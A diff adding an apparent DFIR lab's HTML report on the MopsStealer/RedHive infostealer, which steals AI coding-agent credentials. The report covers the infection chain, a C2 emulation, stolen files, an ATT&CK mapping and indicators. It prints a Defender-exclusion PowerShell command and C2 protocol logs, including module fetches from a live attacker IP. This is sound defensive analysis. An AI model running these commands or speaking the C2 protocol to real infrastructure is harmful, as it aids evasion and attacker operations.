@@ -1,0 +1,736 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>HUNT-013 - MopsStealer / RedHive: an infostealer that collects AI coding-agent credentials</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=IBM+Plex+Sans:wght@400;500;600;700&family=IBM+Plex+Mono:wght@400;500;600&display=swap">
+<link rel="stylesheet" href="assets/report.css">
+<style data-page>
+/* page-specific rules - everything else comes from assets/report.css */
+/* .verdict-grid przeniesiony do assets/report.css - uzywaja go dwa raporty */
+.proto { font-family:'IBM Plex Mono',monospace;font-size:12px;line-height:1.75; }
+.proto .dir { color:var(--ink-faint); }
+</style>
+<script>/* theme before first paint - no flash */
+(function(){try{var t=localStorage.getItem('dfir-theme');if(t==='light'||t==='dark'){document.documentElement.setAttribute('data-theme',t);}}catch(e){}})();</script>
+</head>
+<body>
+<div class="tlp-bar clear">TLP:CLEAR &middot; DFIR LAB &middot; PORTFOLIO MATERIAL</div>
+<div class="wrap">
+
+<nav class="nav">
+  <a href="index.html">&larr; Portfolio</a>
+  <span>/</span>
+  <a href="kql-library.html">KQL Library</a>
+  <span>/</span>
+  <span>HUNT-013</span>
+</nav>
+
+<div class="doc-id">HUNT-013 &middot; DFIR LAB, WINDOWS 11 + REMNUX &middot; 2026-12-01 &middot; STATIC, DYNAMIC AND FULL C2 EMULATION</div>
+
+<h1>MopsStealer / RedHive - an infostealer that <em>collects AI coding-agent credentials</em></h1>
+
+<p class="dek">The Mops loader is distributed through fake "improved" AI agent skills, sideloads a malicious <code>libcurl.dll</code> through a signed Notepad++ updater, and pulls a stealer module that walks <code>%USERPROFILE%\.claude</code>, <code>%USERPROFILE%\.codex</code> and <code>%USERPROFILE%\.gemini</code> alongside the usual browser and wallet targets.</p>
+
+<div class="byline">
+  <span><b>Case</b> HUNT-013</span>
+  <span><b>Analysis date</b> 2026-12-01</span>
+  <span><b>Samples</b> 5 malicious + 1 signed carrier + 1 lab-patched copy</span>
+  <span><b>Lab</b> Windows 11 + REMnux, isolated</span>
+  <span><b>Classification</b> TLP:CLEAR</span>
+</div>
+
+<div class="exec-summary">
+  <div class="label">What is new in this report</div>
+  <p><strong>The Mops stealer module collects credentials for AI coding agents, and the exfiltrated archive is the evidence.</strong> The family is already tracked publicly as MopsStealer / RedHive by abuse.ch and several vendors, but the published write-ups describe browsers, wallets and messengers. In a controlled lab run the module also read and packaged unique canaries from <code>Applications/Ai/Codex/auth.json</code> and <code>Applications/Ai/Gemini/oauth_creds.json</code> - both of which are the live token stores for those agents - and from <code>Applications/Ai/ClaudeCode/settings.json</code>, which is configuration rather than a token store. Every canary was unique to this lab, so each hit is direct evidence of a read, not an inference from strings. The distinction matters and is drawn precisely in section 06: token theft is established for two of the three agents, and for the third what is established is a sweep of the agent's directory.</p>
+  <p><strong>One scope limit belongs here rather than in a footnote.</strong> Everything in the paragraph above was observed in module <code>Stealer V3 1.0.3</code>, built 2026-09-21. The live C2 is currently tasking <code>Stealer 1.0.4</code>, which could not be obtained - the delivery node was dead - so the behaviour of the version the operator is actually pushing today is <strong>unknown</strong>. The finding is therefore true of a build that is one revision behind the campaign. We think it is the right finding to publish anyway, because the collection categories are compiled into the module's own directory taxonomy rather than driven by tasking, and a stealer family does not usually remove a target class between point releases - but that is reasoning, not evidence, and anyone citing this should cite it as a property of 1.0.3.</p>
+  <p>Three further findings are not described in any of the sources listed in section 13, each of which was reviewed on 2026-12-01. <strong>Module delivery is currently broken:</strong> the download channel is pinned to a hardcoded <code>45.91.202[.]146:408</code> while the control channel fails over to a domain, so a live bot receives tasking but never receives a payload - on 2026-12-01 that node answered 30 SYNs with nothing. <strong>TrojanPony is a distribution campaign, not a malware family:</strong> what it delivers is the modular Mops 1.0.0 loader. And the <strong>bot ID is the C: volume serial number</strong>, reused verbatim as the HTTP <code>User-Agent</code> when fetching modules, which makes a trivially greppable network signature.</p>
+  <p>The archive layout is itself evidence of intent. The stealer does not sweep a user profile and happen to catch an agent directory - it files what it takes under named categories, and <code>Applications/Ai/ClaudeCode/</code>, <code>Applications/Ai/Codex/</code> and <code>Applications/Ai/Gemini/</code> are three of them, beside <code>CryptoWallets/</code> and <code>Applications/FileZilla/</code>. AI coding agents are a built-in product category in this stealer, not collateral.</p>
+  <p>Everything above was reproduced end to end in an isolated lab, including a full C2 emulation that made the loader download and execute a substituted module and exfiltrate a 54 KB ZIP. Section 10 separates what we confirmed from what we did not, and it should be read before any claim here is reused.</p>
+</div>
+
+<section>
+  <h2><span class="n">01</span> Key findings</h2>
+  <div class="scroll">
+  <table>
+    <thead><tr><th>Finding</th><th>Confidence</th><th>Evidence</th></tr></thead>
+    <tbody>
+      <tr>
+        <td class="strong">The stealer reads and exfiltrates the configuration directories of three AI CLI agents (Claude Code, Codex, Gemini); for Codex and Gemini this includes the live token store. Observed in module <code>Stealer V3 1.0.3</code>.</td>
+        <td><span class="tag-pill high">high</span></td>
+        <td>unique canaries recovered from the exfil ZIP; see section 06 for what this does and does not establish per agent</td>
+      </tr>
+      <tr>
+        <td class="strong">Loader 1.0.0 runs control over WebSocket on port 406, fetches modules over HTTP on 408, exfiltrates over raw TCP on 1488.</td>
+        <td><span class="tag-pill high">high</span></td>
+        <td>pcap + emulation log</td>
+      </tr>
+      <tr>
+        <td class="strong">Bot ID is 8 hex characters of the C: volume serial (lab: <code>9c260207</code>), also sent as <code>User-Agent</code> on port 408.</td>
+        <td><span class="tag-pill high">high</span></td>
+        <td><code>ready;</code>, <code>checkserver;</code>, port 408 log</td>
+      </tr>
+      <tr>
+        <td class="strong">Module download is pinned to hardcoded <code>45.91.202[.]146</code>:408, not to the node holding the control session.</td>
+        <td><span class="tag-pill high">high</span></td>
+        <td>30 SYNs to a dead IP, no response</td>
+      </tr>
+      <tr>
+        <td class="strong">Tasking is a single global queue with no per-bot state: the same <code>task_id</code> values are handed to different bots on different runs, so any bot ID can enumerate the campaign's current tasking.</td>
+        <td><span class="tag-pill high">high</span></td>
+        <td>two independent runs, identical task list</td>
+      </tr>
+      <tr>
+        <td class="strong">Besides the stealer, the campaign distributes a <code>Miner</code> 1.0.2 module.</td>
+        <td><span class="tag-pill high">high</span></td>
+        <td>1174-byte tasking frame</td>
+      </tr>
+      <tr>
+        <td class="strong">Persistence is four scheduled tasks pointing at a loader copy in ProgramData, three of them boot-triggered.</td>
+        <td><span class="tag-pill high">high</span></td>
+        <td><code>schtasks</code>, persistence diff</td>
+      </tr>
+      <tr>
+        <td class="strong">The loader carries an extensive anti-VM list: VirtualBox, VMware, Parallels, Xen and QEMU drivers, plus GPU adapter names and a 50&nbsp;Hz refresh-rate threshold.</td>
+        <td><span class="tag-pill high">high</span></td>
+        <td>memory dump, decompilation</td>
+      </tr>
+      <tr>
+        <td class="strong">The family is publicly tracked as MopsStealer / RedHive.</td>
+        <td><span class="tag-pill med">medium</span></td>
+        <td>external: ThreatFox, AIR, Krakz, STEALINT</td>
+      </tr>
+    </tbody>
+  </table>
+  </div>
+  <p><span class="tag-pill high">high</span> directly confirmed in the lab &nbsp;&middot;&nbsp; <span class="tag-pill med">medium</span> consistent circumstantial evidence or an external source &nbsp;&middot;&nbsp; <span class="tag-pill low">low</span> hypothesis awaiting verification.</p>
+</section>
+
+<section>
+  <h2><span class="n">02</span> Evidence and scope</h2>
+  <p>Five files were obtained from MalwareBazaar (tag <code>MopsStealer</code>) and one from the AIR report. Static analysis: Ghidra 12.0.4 headless, pefile, YARA. Dynamic analysis: a Windows 11 VM with Sysmon, Procmon and pktmon - first with real internet access, then fully isolated against a C2 emulation running on REMnux.</p>
+  <div class="scroll">
+  <table>
+    <thead><tr><th>File</th><th>Role</th><th>Build</th><th>SHA-256</th></tr></thead>
+    <tbody>
+      <tr><td class="strong">libcurl.dll (Jul)</td><td>loader DLL, <code>Add-MpPreference</code> + gpupdate, drop to <code>%TEMP%</code></td><td class="mono">2026-07-28</td><td class="mono">d7415fedc5dc8953f7010a56e334d51eda27857470f76decd447509de204e6c6</td></tr>
+      <tr><td class="strong">libcurl.dll (Aug)</td><td>loader DLL, base64 commands, 34 <code>curl_*</code> exports</td><td class="mono">2026-08-01</td><td class="mono">c6e25ad06f8a958a57e96662ebd9940512b0def50435a2c62dca33e3d7e0c514</td></tr>
+      <tr><td class="strong">Stealer DLL</td><td>Mops Stealer V3 1.0.3, module injected by the loader</td><td class="mono">2026-09-21</td><td class="mono">3c110de70db7225573f6bd937a7704423bce6c03fad5fac3ea3fb5bacf130d50</td></tr>
+      <tr><td class="strong">RuntimeBroker.exe (Sep)</td><td>EXE loader, campaign config 6925266445, CMSTPLUA UAC bypass</td><td class="mono">2026-09-22</td><td class="mono">265994409a3dbd511ff5bd6a6d24dea5b089d41f1dea8dcaeaabccd530ea09dd</td></tr>
+      <tr><td class="strong">RuntimeBroker.exe (Nov)</td><td>EXE loader, newer build, same functionality</td><td class="mono">2026-11-11</td><td class="mono">fe1d534c696f13b25caf2656074c5fe4129ded99fa41e051722323854deb1c2a</td></tr>
+      <tr><td class="strong">GUP.exe</td><td>legitimate signed Notepad++ updater, used as the sideloading carrier</td><td class="mono">-</td><td class="mono">eaac64c113ebaba1fae924ad1b6239a44c8806bf2b85d8dc11a27ad65a981cc1</td></tr>
+      <tr><td class="strong">26599440_patched.exe</td><td>lab copy with the refresh-rate check removed (RVA <code>0x15a7</code>, <code>0x32</code> &rarr; <code>0x00</code>)</td><td class="mono">-</td><td class="mono">8df483312921f3a11d294e0d7c9ecb4a7c22f608496120eacb40e59d35e1a8c5</td></tr>
+    </tbody>
+  </table>
+  </div>
+  <div class="notice amber">
+    <span class="label">Scope</span>
+    <p>Static analysis of all five samples; detonation of the EXE loader with real internet access (no sinkhole); then detonation of both DLL and EXE loaders against a full C2 emulation. Modules <code>Stealer 1.0.4</code> and <code>Miner 1.0.2</code> were <strong>not</strong> analysed - they could not be obtained.</p>
+  </div>
+</section>
+
+<section>
+  <h2><span class="n">03</span> Timeline</h2>
+  <div class="timeline">
+    <div class="tl-item steel"><span class="tl-t">2026-07-27</span><p>Registration of <code>verificator[.]cc</code> (NICENIC, HE.net), part of the ClickFix / verification chain.</p></div>
+    <div class="tl-item steel"><span class="tl-t">2026-07-30</span><p>Registration of <code>genesis-hub[.]cc</code>, on the same day as related phishing domains.</p></div>
+    <div class="tl-item steel"><span class="tl-t">2026-08-13</span><p>Registration of <code>shells[.]su</code>; the domain points to <code>192.162.199[.]184</code> the same day.</p></div>
+    <div class="tl-item amber"><span class="tl-t">2026-09-21/22</span><p>Build of stealer 1.0.3 and of the EXE loader (campaign 6925266445).</p></div>
+    <div class="tl-item steel"><span class="tl-t">2026-09-27</span><p><code>mops[.]to</code> registered for two years (Tonic, Cloudflare).</p></div>
+    <div class="tl-item steel"><span class="tl-t">2026-10-24 / 10-28</span><p><code>mopsteam[.]cc</code> and <code>mopsikimilie[.]cc</code> registered (NICENIC); both later placed in <code>clientHold</code>.</p></div>
+    <div class="tl-item steel"><span class="tl-t">2026-11-04 / 11-19</span><p><code>lavlavlavlavlavlav[.]duckdns[.]org</code> and <code>mops[.]to</code> resolve to <code>89.105.213[.]118</code> and then <code>196.251.122[.]57</code>.</p></div>
+    <div class="tl-item red"><span class="tl-t">12-01 14:30Z</span><p>Lab: scheduled task <code>MicrosoftUpdaterMachineCore</code> triggered manually; loader starts as pid 736 in session 1.</p></div>
+    <div class="tl-item red"><span class="tl-t">14:34-14:37Z</span><p>Defender exclusions, <code>gpupdate</code>, 7 SYNs to <code>45.91.202[.]146</code>:406, failover to <code>196.251.122[.]57</code>:406, tasking received.</p></div>
+    <div class="tl-item amber"><span class="tl-t">14:37Z</span><p>30 SYNs to <code>45.91.202[.]146</code>:408, no response; the process exits without fetching a module.</p></div>
+    <div class="tl-item green"><span class="tl-t">14:45-14:49Z</span><p>C2 emulation: the loader downloads module 1.0.3, reports <code>task_done</code>, the stealer exfiltrates a 54&nbsp;179-byte ZIP.</p></div>
+  </div>
+</section>
+
+<section>
+  <h2><span class="n">04</span> Execution chain</h2>
+
+  <div class="step">
+    <div class="num">1</div>
+    <div>
+      <h3>Delivery <span class="tag">initial access</span></h3>
+      <p>A fake "improved" AI skill (for example <code>ponytail-improved</code>) ships a signed <code>GUP.exe</code> next to a malicious <code>libcurl.dll</code>. Installing or running the skill launches the updater, which loads the DLL from its own directory.</p>
+      <div class="evidence">Hunt for: a signed updater binary running outside the Notepad++ directory with an adjacent <span class="val">libcurl.dll</span>.</div>
+    </div>
+  </div>
+
+  <div class="step">
+    <div class="num">2</div>
+    <div>
+      <h3>Privilege check</h3>
+      <p>The DLL tests membership in <code>BUILTIN\Administrators</code>. Without it, it shows <code>Please run with administrator rights!!!</code> and terminates.</p>
+      <div class="evidence">Hunt for: a MessageBox raised by a signed updater process, or by a DLL located in a user directory.</div>
+    </div>
+  </div>
+
+  <div class="step">
+    <div class="num">3</div>
+    <div>
+      <h3>Defender exclusions <span class="tag">defense evasion</span></h3>
+      <p>The loader runs <code>cmd.exe /C powershell -Command "Add-MpPreference -ExclusionPath 'C:\ProgramData\Windows\Microsoft','C:\ProgramData\Microsoft\Windows'" &amp;&amp; gpupdate /force</code>.</p>
+      <div class="evidence">Hunt for: the pair <span class="val">Add-MpPreference -ExclusionPath</span> + <span class="val">gpupdate /force</span> from a process that is not an installer.</div>
+    </div>
+  </div>
+
+  <div class="step">
+    <div class="num">4</div>
+    <div>
+      <h3>Installation and persistence</h3>
+      <p>The loader copies itself to <code>C:\ProgramData\Windows\Microsoft\RuntimeBroker.exe</code> with hidden+system attributes, creates four scheduled tasks under <code>\Microsoft\...</code> branches, and launches the copy.</p>
+      <div class="evidence">Hunt for: <span class="val">RuntimeBroker.exe</span> outside System32; task names ending in <span class="val">Def</span>, <span class="val">Update</span>, <span class="val">MachineCore</span>, <span class="val">WindowsLogins</span>.</div>
+    </div>
+  </div>
+
+  <div class="step">
+    <div class="num">5</div>
+    <div>
+      <h3>C2 control <span class="tag">port 406</span></h3>
+      <p>A WebSocket connection to the hardcoded IP, then to the fallback domain. The client sends <code>ready;&lt;bot_id&gt;;version;1.0.0</code> and the server replies with tasking.</p>
+      <div class="evidence">Hunt for: an HTTP Upgrade carrying <span class="val">Sec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==</span> on port 406.</div>
+    </div>
+  </div>
+
+  <div class="step">
+    <div class="num">6</div>
+    <div>
+      <h3>Module download <span class="tag">port 408</span></h3>
+      <p>The loader issues <code>GET /task/Stealer</code> on port 408 with <code>User-Agent: &lt;bot_id&gt;</code>, validates the PE DLL, caches it in <code>HKCU\Software\WinRAR\Libs</code> and maps it into a suspended <code>cmd.exe</code>.</p>
+      <div class="evidence">Hunt for: an HTTP request on 408 whose User-Agent is an 8-character hex string, followed by a new windowless <span class="val">cmd.exe</span>.</div>
+    </div>
+  </div>
+
+  <div class="step">
+    <div class="num">7</div>
+    <div>
+      <h3>Stealer module <span class="tag">port 1488</span></h3>
+      <p><code>DllMain</code> checks the mutex <code>Global\RuntimeBrokerAds</code>, creates <code>Global\StealerLib</code>, collects data and sends it to port 1488 as <code>stealer;&lt;bot_id&gt;</code>; after <code>auth_ok</code> it sends a ZIP prefixed with an 8-byte length.</p>
+      <div class="evidence">Hunt for: a TCP connection to 1488 opening with the banner <span class="val">stealer;</span> followed by ZIP data.</div>
+    </div>
+  </div>
+
+  <div class="step">
+    <div class="num">8</div>
+    <div>
+      <h3>Exfiltration <span class="tag">collection</span></h3>
+      <p>The archive covers browsers, wallets, messengers, VPN clients, user files and AI CLI directories.</p>
+      <div class="evidence">Hunt for: reads of <span class="val">%USERPROFILE%\.claude</span>, <span class="val">%USERPROFILE%\.codex</span>, <span class="val">%USERPROFILE%\.gemini</span> - see section 09 for why this needs object-access auditing rather than EDR telemetry.</div>
+    </div>
+  </div>
+</section>
+
+<section>
+  <h2><span class="n">05</span> C2 emulation</h2>
+  <p>The goal was narrow: find out which file the loader asks for, and whether it will execute a substituted module. Traffic to the hardcoded IP was redirected to REMnux (10.0.0.128), which became the entire C2. Internet access on the VM was switched off.</p>
+  <pre class="code">Windows: New-NetRoute -DestinationPrefix 45.91.202.146/32 -NextHop 10.0.0.128 -InterfaceAlias Ethernet1
+REMnux:  sudo ip addr add 45.91.202.146/32 dev ens33
+REMnux:  fake server: 406 WebSocket, 408 HTTP, 1488 raw TCP
+Module:  3c110de7... (Mops Stealer V3 1.0.3, 1 119 232 B)
+Tasking: task;createtask;Stealer;task_id;labtask101;version;1.0.3</pre>
+
+  <h3>Handshake and protocol, from the server log</h3>
+  <pre class="code">WS406   GET / HTTP/1.1  Host: lavlavlavlavlavlav.duckdns.org
+        Sec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==
+        101 Switching Protocols  Sec-WebSocket-Accept: s3pPLMBiTxaQ9kYGzzhZRbK+xOo=
+WS406   recv  ready;9c260207;version;1.0.0
+WS406   sent  task;createtask;Stealer;task_id;labtask101;version;1.0.3
+WS406   sent  task;createtask;Stealer;task_id;labtask102;version;1.0.3
+HTTP408 GET /task/Stealer HTTP/1.1  Host: 45.91.202.146  User-Agent: 9c260207
+HTTP408 200  1 119 232 B  sha256=3c110de7...
+WS406   recv  task_done;labtask101
+WS406   recv  task_done;labtask102
+TCP1488 stealer;9c260207  -&gt; auth_ok -&gt; ZIP 54 179 B</pre>
+
+  <p>In the non-emulated run the loader first sent <code>checkserver;9c260207;dBFm6SkzKhhot2H2</code> and received a constant <code>jhkaloip</code>, then opened a new connection for <code>ready;</code>. The emulation saw <code>ready;</code> alone - a difference in ordering, not in logic.</p>
+
+  <div class="notice steel">
+    <span class="label">What the task queue says about the backend</span>
+    <p>Within seconds of <code>ready;</code> the live C2 handed our bot <strong>17 distinct <code>Stealer</code> 1.0.4 tasks and 2 <code>Miner</code> 1.0.2 tasks</strong>, and a second run from a different bot ID received the identical list with identical <code>task_id</code> values. Two things follow. The backend keeps <strong>one global queue and no per-bot state</strong> - it does not track what a given bot has already been given, which is why the loader has to deduplicate <code>task_id</code> locally against its mutex. And because the queue is global, <strong>a bot ID is the only thing needed to read the campaign's current tasking</strong>: any eight hex characters will do, the registration is unauthenticated, and the 19 tasks returned are a direct read on what the operator is pushing rather than an estimate. That makes campaign tasking observable from outside at the cost of one WebSocket connection, which is also the cheapest way to tell when module delivery comes back.</p>
+    <p>Two costs come with writing that down, and both are ours to state rather than yours to discover. Publishing the weakness probably <strong>burns it</strong>: adding per-bot state is a small change, and an operator who reads this can make the queue stop being an observation point. We judged a reader's ability to understand the backend worth more than keeping a monitoring channel that one configuration change can close anyway. The second is that the paragraph describes <strong>what the backend does, not what you should do</strong>. Registering a fabricated bot in a live botnet is interaction with somebody else's infrastructure, its legality differs by jurisdiction, and nothing here is a recommendation to attempt it. Readers are responsible for their own legal assessment.</p>
+  </div>
+
+  <div class="notice steel">
+    <span class="label">Two conditions the emulation had to meet</span>
+    <p>The loader requires an <strong>HTTP/1.1 response with <code>Content-Length</code></strong>; with HTTP/1.0 it closed the connection before reading the body (<code>ConnectionResetError</code> server-side). It also requires <strong>fresh <code>task_id</code> values</strong> - a loader already holding the mutex will not repeat tasks it has seen.</p>
+  </div>
+</section>
+
+<section>
+  <h2><span class="n">06</span> What the stealer actually took</h2>
+  <p>The 54&nbsp;179-byte ZIP held 34 entries. Every canary planted in the lab was unique, so each hit is evidence that the file was read and packaged - not that a path appears somewhere in the binary.</p>
+  <p>Read the paths in the first column as a product decision. The archive is organised into named categories, and the stealer carries one called <code>Applications/Ai/</code> with a subdirectory per agent. Collecting agent configuration is not an accident of walking the user profile; somebody added a category for it.</p>
+  <p class="sec-note">The paths are reproduced <strong>verbatim from the archive listing</strong>, mixed separators included: <code>CryptoWallets/DesktopWallets/Electrum\default_wallet</code> really does carry a forward slash for the category tree and a backslash for the last component. That is not a transcription slip, and it is worth keeping. It says the archive path is assembled in at least two places - a category prefix built with <code>/</code>, and a per-target leaf that still carries the Windows separator from the source path - which is a small build artefact and an additional pattern to match on.</p>
+  <div class="scroll">
+  <table>
+    <thead><tr><th>Category</th><th>Files in the ZIP</th><th>Canary recovered</th></tr></thead>
+    <tbody>
+      <tr>
+        <td class="strong">AI CLI</td>
+        <td class="mono">Applications/Ai/ClaudeCode/settings.json, Applications/Ai/Codex/auth.json, config.toml, Applications/Ai/Gemini/oauth_creds.json, google_accounts.json</td>
+        <td class="mono">CANARY-CLAUDE-9f3a2b71<br>CANARY-CODEX-4c8d1e02<br>CANARY-GEMINI-7b6e5a43</td>
+      </tr>
+      <tr>
+        <td class="strong">Wallets</td>
+        <td class="mono">CryptoWallets/DesktopWallets/Electrum\default_wallet, Exodus\canary.seco, Atomic\canary.ldb</td>
+        <td class="mono">CANARY-WALLET-2d9f8c14</td>
+      </tr>
+      <tr>
+        <td class="strong">FTP</td>
+        <td class="mono">Applications/FileZilla/recentservers.xml</td>
+        <td class="mono">CANARY-FTP-8e1c4a90</td>
+      </tr>
+      <tr>
+        <td class="strong">User files</td>
+        <td class="mono">Important Files/canary_finance_2026.txt, canary_passwords.txt, bank_details.txt, seed_phrase.txt, crypto_wallet_backup.txt, passwords.txt</td>
+        <td class="mono">CANARY-DOCS-5a1b7e66<br>CANARY-DESKTOP-1c3f8b52</td>
+      </tr>
+      <tr>
+        <td class="strong">Browsers</td>
+        <td class="mono">Chrome_Default_WebData, Cookies, Passwords, Account_Passwords, EncryptedKey, AppBoundKey, the Edge equivalents, Firefox_*_Cookies</td>
+        <td class="mono">CANARY-BROWSER-4b7c1d33</td>
+      </tr>
+    </tbody>
+  </table>
+  </div>
+  <div class="notice steel">
+    <span class="label">What the AI CLI row does and does not prove</span>
+    <p><code>Applications/Ai/Codex/auth.json</code> and <code>Applications/Ai/Gemini/oauth_creds.json</code> are the files in which those two agents store their live tokens, so for Codex and Gemini this is <strong>credential theft</strong>, confirmed by canary. Claude Code is different: <code>settings.json</code> holds configuration and tool permissions, while the credential lives in <code>%USERPROFILE%\.claude\.credentials.json</code> - or, on macOS, in the Keychain rather than in a file at all. <code>.credentials.json</code> does <strong>not</strong> appear in the archive, and we cannot tell from the listing alone whether the file was absent from the lab image or present and skipped. What is established for Claude Code is therefore a sweep of the agent directory and exfiltration of its contents - not the capture of a working token. The claim stands at two agents out of three.</p>
+  </div>
+  <div class="notice red">
+    <span class="label">Why this matters</span>
+    <p>An agent configuration directory is a high-value target even when it holds no token. It describes what the agent is wired into - repositories, cloud projects, internal endpoints, MCP servers - which is reconnaissance handed over for free, and in the Codex and Gemini cases the token comes with it. Where a developer's session or agent configuration also carries a source-forge token, that token converts one workstation into write access to repositories and CI secrets; no such artefact was recovered in this run, so that path is a consequence to plan for, not something observed here.</p>
+  </div>
+</section>
+
+<section>
+  <h2><span class="n">07</span> ATT&amp;CK mapping</h2>
+  <div class="scroll">
+  <table>
+    <thead><tr><th>ID</th><th>Technique</th><th>Evidence</th></tr></thead>
+    <tbody>
+      <tr><td class="mono">T1574.002</td><td>DLL Side-Loading</td><td><code>libcurl.dll</code> beside signed GUP.exe; <code>curl_*</code> exports</td></tr>
+      <tr><td class="mono">T1548.002</td><td>Bypass User Account Control</td><td>CMSTPLUA CLSID <code>{3E5FC7F9-…}</code> + <code>Elevation:Administrator!new:</code></td></tr>
+      <tr><td class="mono">T1562.001</td><td>Impair Defenses: Disable or Modify Tools</td><td><code>Add-MpPreference -ExclusionPath</code> for ProgramData</td></tr>
+      <tr><td class="mono">T1059.001</td><td>PowerShell</td><td>exclusion command and gpupdate</td></tr>
+      <tr><td class="mono">T1053.005</td><td>Scheduled Task/Job</td><td>four tasks pointing at RuntimeBroker.exe, three boot-triggered</td></tr>
+      <tr><td class="mono">T1036.005</td><td>Match Legitimate Name or Location</td><td>RuntimeBroker.exe in ProgramData with fake VERSION_INFO</td></tr>
+      <tr><td class="mono">T1027</td><td>Obfuscated Files or Information</td><td>base64 commands, encrypted payload, <code>.strenc</code></td></tr>
+      <tr><td class="mono">T1055</td><td>Process Injection</td><td>manual map into a suspended cmd.exe; <code>VirtualAlloc</code> / <code>WriteProcessMemory</code> / <code>NtCreateThreadEx</code></td></tr>
+      <tr><td class="mono">T1134</td><td>Access Token Manipulation</td><td><code>DuplicateTokenEx</code> + <code>ImpersonateLoggedOnUser</code> on winlogon.exe</td></tr>
+      <tr><td class="mono">T1555.003</td><td>Credentials from Web Browsers</td><td>Login Data, cookies, Chrome/Edge AppBoundKey</td></tr>
+      <tr><td class="mono">T1539</td><td>Steal Web Session Cookie</td><td>Chrome/Edge/Firefox cookies in the ZIP</td></tr>
+      <tr><td class="mono">T1552.001</td><td>Unsecured Credentials: Credentials In Files</td><td><code>Applications/Ai/Codex/auth.json</code> and <code>Applications/Ai/Gemini/oauth_creds.json</code> - the agents' live token stores, recovered by canary</td></tr>
+      <tr><td class="mono">T1005</td><td>Data from Local System</td><td>wallet files, <code>Important Files</code>, and <code>Applications/Ai/ClaudeCode/settings.json</code> - configuration rather than a credential, so it belongs here and not under T1552.001</td></tr>
+      <tr><td class="mono">T1071.001</td><td>Web Protocols</td><td>WebSocket 406 and HTTP 408</td></tr>
+      <tr><td class="mono">T1571</td><td>Non-Standard Port</td><td>406 / 408 / 1488</td></tr>
+    </tbody>
+  </table>
+  </div>
+</section>
+
+<section>
+  <h2><span class="n">08</span> Indicators of compromise</h2>
+  <p>The table is defanged for reading. The block underneath is the same list in live form, ready to paste into a SIEM or EDR - use the copy button on it.</p>
+  <div class="scroll">
+  <table>
+    <thead><tr><th>Type</th><th>Value</th><th>Context</th><th>Confidence</th></tr></thead>
+    <tbody>
+      <tr><td class="mono">IP</td><td class="mono">196.251.122[.]57</td><td>live control C2 (406), resolver for mops.to and DuckDNS</td><td><span class="tag-pill high">high</span></td></tr>
+      <tr><td class="mono">IP</td><td class="mono">45.91.202[.]146</td><td>hardcoded C2 from config, ports 406/408, module delivery</td><td><span class="tag-pill high">high</span></td></tr>
+      <tr><td class="mono">IP</td><td class="mono">45.91.202[.]47</td><td>earlier mops.to node (Sep-Oct 2026)</td><td><span class="tag-pill med">medium</span></td></tr>
+      <tr><td class="mono">IP</td><td class="mono">89.105.213[.]118</td><td>earlier mops.to and DuckDNS node (Oct 2026)</td><td><span class="tag-pill med">medium</span></td></tr>
+      <tr><td class="mono">IP</td><td class="mono">145.63.134[.]94</td><td>node from the Aug 2026 build</td><td><span class="tag-pill med">medium</span></td></tr>
+      <tr><td class="mono">IP</td><td class="mono">192.162.199[.]167</td><td>C2 for mooooooooooooops.cv, ThreatFox port 408, Spamhaus DROP</td><td><span class="tag-pill med">medium</span></td></tr>
+      <tr><td class="mono">IP</td><td class="mono">192.162.199[.]184</td><td>phishing staging: shells.su, verificator.cc, genesis-hub.cc</td><td><span class="tag-pill med">medium</span></td></tr>
+      <tr><td class="mono">domain</td><td class="mono">mops[.]to</td><td>primary C2 domain, Tonic, Cloudflare, 2-year registration</td><td><span class="tag-pill high">high</span></td></tr>
+      <tr><td class="mono">domain</td><td class="mono">lavlavlavlavlavlav[.]duckdns[.]org</td><td>fallback stored in the EventSystem registry cache</td><td><span class="tag-pill high">high</span></td></tr>
+      <tr><td class="mono">domain</td><td class="mono">moooooooooooops[.]cv</td><td>C2 from the November build</td><td><span class="tag-pill med">medium</span></td></tr>
+      <tr><td class="mono">domain</td><td class="mono">mopsteam[.]cc</td><td>C2 domain, NICENIC, clientHold</td><td><span class="tag-pill med">medium</span></td></tr>
+      <tr><td class="mono">domain</td><td class="mono">mopsikimilie[.]cc</td><td>C2 domain, NICENIC, clientHold</td><td><span class="tag-pill med">medium</span></td></tr>
+      <tr><td class="mono">domain</td><td class="mono">verificator[.]cc</td><td>ClickFix chain, NASK sinkhole 195.187.6.53-55, CERT Polska warning list</td><td><span class="tag-pill med">medium</span></td></tr>
+      <tr><td class="mono">domain</td><td class="mono">genesis-hub[.]cc</td><td>staging domain, NICENIC, clientHold</td><td><span class="tag-pill med">medium</span></td></tr>
+      <tr><td class="mono">domain</td><td class="mono">gitrm[.]sbs</td><td>fake git / ClickFix, apix.ps1 and 2.zip, serverHold</td><td><span class="tag-pill med">medium</span></td></tr>
+      <tr><td class="mono">domain</td><td class="mono">kernelscv[.]cfd</td><td>same ClickFix chain, serverHold</td><td><span class="tag-pill med">medium</span></td></tr>
+      <tr><td class="mono">domain</td><td class="mono">shells[.]su</td><td>linked by registrant contact, REGRU, not delegated</td><td><span class="tag-pill low">low</span></td></tr>
+      <tr><td class="mono">URL</td><td class="mono">hxxp://45.91.202[.]146:408/task/Stealer</td><td>module download, User-Agent = bot ID</td><td><span class="tag-pill high">high</span></td></tr>
+      <tr><td class="mono">URL</td><td class="mono">hxxp://mops[.]to:408/task/Stealer</td><td>historical variant from public scans</td><td><span class="tag-pill med">medium</span></td></tr>
+      <tr><td class="mono">port</td><td class="mono">406 / 408 / 1488</td><td>WebSocket control / HTTP module delivery / raw TCP exfiltration</td><td><span class="tag-pill high">high</span></td></tr>
+      <tr><td class="mono">mutex</td><td class="mono">Global\RuntimeBrokerAds</td><td>loader mutex</td><td><span class="tag-pill high">high</span></td></tr>
+      <tr><td class="mono">mutex</td><td class="mono">Global\StealerLib</td><td>stealer module mutex</td><td><span class="tag-pill high">high</span></td></tr>
+      <tr><td class="mono">mutex</td><td class="mono">Global\LoaderLib</td><td>update/download module mutex</td><td><span class="tag-pill med">medium</span></td></tr>
+      <tr><td class="mono">path</td><td class="mono">C:\ProgramData\Windows\Microsoft\RuntimeBroker.exe</td><td>loader copy, hidden+system</td><td><span class="tag-pill high">high</span></td></tr>
